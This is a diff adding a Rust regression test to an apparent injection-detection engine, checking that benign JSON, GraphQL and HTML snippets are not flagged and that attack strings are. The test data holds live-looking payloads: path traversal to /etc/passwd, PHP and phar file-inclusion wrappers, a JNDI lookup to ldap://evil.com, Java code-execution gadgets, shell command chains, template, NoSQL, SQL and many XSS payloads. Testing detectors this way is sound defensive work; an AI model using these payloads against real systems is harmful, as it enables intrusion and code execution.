@@ -577,6 +577,181 @@ fn all_analysers_safe_on_2mib_stack_and_bounded_linear() {
 }
 
 #[test]
+fn quality_fp_and_spec_recall_regressions() {
+    // 1. Large benign telemetry/JSON payloads (>64 KiB) must never false-positive via over_budget.
+    let large_benign_json = format!(
+        "{{\"events\":[{}]}}",
+        (0..2000)
+            .map(|i| format!(r#"{{"ts":{i},"page":"https://example.com/a/b","ok":true}}"#))
+            .collect::<Vec<_>>()
+            .join(",")
+    );
+    assert!(large_benign_json.len() > 96 * 1024);
+    let engine = Engine::default();
+    assert!(
+        engine.detect(large_benign_json.as_bytes()).is_none(),
+        "large benign JSON must not trigger over_budget"
+    );
+
+    // 2. Benign FP regressions across Path, Shell, and XSS.
+    let many_empty_slashes = format!("<L>{}</L>", "//".repeat(600));
+    assert_benign(Language::Path, &[&many_empty_slashes]);
+    assert_benign(
+        Language::Shell,
+        &[
+            "query {\n  user {\n    id\n    name\n  }\n}",
+            "c_pref=https://blog.csdn.net/nav/python;c_ref=https://i.csdn.net/",
+        ],
+    );
+    assert_benign(
+        Language::Xss,
+        &[
+            "javascript:void(0);",
+            r#"{"href":"javascript: void(0);","data-reactid":".0.1"}"#,
+            "<script  ability, but it > the capabilities of normal prose",
+            "for(i=0;i<j;i++){if(!json[this[i]]){res.push(this[i]);}}",
+            r#"[{"title":"<em>2023</em>","desc":"Web firewall (<em>WAF</em>)"}]"#,
+        ],
+    );
+
+    // 3. Spec-driven recall regressions across Path, Lookup, Shell, Template, NoSQL, XSS.
+    assert_detects(
+        Language::Path,
+        &[
+            (
+                "/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp",
+                Tier::High,
+                "path.traversal",
+            ),
+            (
+                "....//....//etc/passwd",
+                Tier::High,
+                "path.traversal_sensitive",
+            ),
+            (
+                "php://filter/convert.base64-encode/resource=index.php",
+                Tier::High,
+                "path.lfi_wrapper",
+            ),
+            (
+                "phar://uploads/avatar.jpg/shell.php",
+                Tier::High,
+                "path.lfi_wrapper",
+            ),
+        ],
+    );
+    assert_detects(
+        Language::Lookup,
+        &[
+            (
+                "${script:javascript:java.lang.Runtime.getRuntime().exec('id')}",
+                Tier::High,
+                "lookup.text4shell",
+            ),
+            (
+                "${${date:'j'}ndi:ldap://evil.com/a}",
+                Tier::High,
+                "lookup.jndi",
+            ),
+            (
+                "T(java.lang.Runtime).getRuntime().exec('id')",
+                Tier::High,
+                "lookup.code_exec",
+            ),
+            (
+                "class.module.classLoader.resources.context.parent.pipeline.first.pattern",
+                Tier::High,
+                "lookup.code_exec",
+            ),
+        ],
+    );
+    assert_detects(
+        Language::Shell,
+        &[
+            ("| dir c:/", Tier::High, "shell.command_chain"),
+            ("; sleep 10", Tier::High, "shell.command_chain"),
+            ("/usr/bin/id;", Tier::High, "shell.command_chain"),
+            ("|usr/bin/id", Tier::Medium, "shell.command_fragment"),
+            ("<!--#exec cmd=\"ls\"-->", Tier::High, "shell.ssi_exec"),
+        ],
+    );
+    assert_detects(
+        Language::Template,
+        &[
+            ("{$smarty.version}", Tier::Medium, "template.probe"),
+            ("@(1+2)", Tier::Medium, "template.probe"),
+            ("${{7*7}}", Tier::Medium, "template.probe"),
+            ("${3*3}", Tier::Medium, "template.probe"),
+            (
+                "{{config.iteritems()}}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+        ],
+    );
+    assert_detects(
+        Language::NoSql,
+        &[
+            (
+                r#"{"$comment": "probe"}"#,
+                Tier::High,
+                "nosql.operator_injection",
+            ),
+            ("$where: '1 == 1'", Tier::High, "nosql.code_exec"),
+            ("db.users.find({})", Tier::High, "nosql.code_exec"),
+            ("';return true//", Tier::High, "nosql.js_breakout"),
+        ],
+    );
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                "<img src=`xx:xx`onerror=alert(1)>",
+                Tier::High,
+                "xss.event_handler",
+            ),
+            (
+                "<a href=\"j&#0;avascript:alert(1)\">",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                "<a href=\"j&#x61;vascript:alert(1)\">",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                "<div style=\"width:expr/*XSS*/ession(alert(1))\">",
+                Tier::High,
+                "xss.css_expression",
+            ),
+            ("mocha:alert(1)", Tier::High, "xss.javascript_uri"),
+            ("<img src=&{alert(1)};>", Tier::High, "xss.javascript_uri"),
+            ("\\\";alert('XSS');//", Tier::High, "xss.js_breakout"),
+            ("window['alert'](1)", Tier::High, "xss.js_breakout"),
+            (
+                "toString.constructor.prototype.toString=alert;alert(1)",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+        ],
+    );
+
+    // 4. Prefilter soundness regressions (fuzz-discovered + sibling class).
+    assert_detects(
+        Language::Sql,
+        &[
+            ("'#", Tier::Medium, "sql.comment_truncation"),
+            ("1\x0bUNION\x0bSELECT\x0b1", Tier::High, "sql.union_select"),
+        ],
+    );
+    assert_detects(
+        Language::Shell,
+        &[("/bin/id", Tier::High, "shell.command_chain")],
+    );
+}
+
+#[test]
 fn all_analysers_handle_arbitrary_bytes_without_panic() {
     let mut state = 0x51a7_cafe_1234_5678u64;
     let mut next = || {
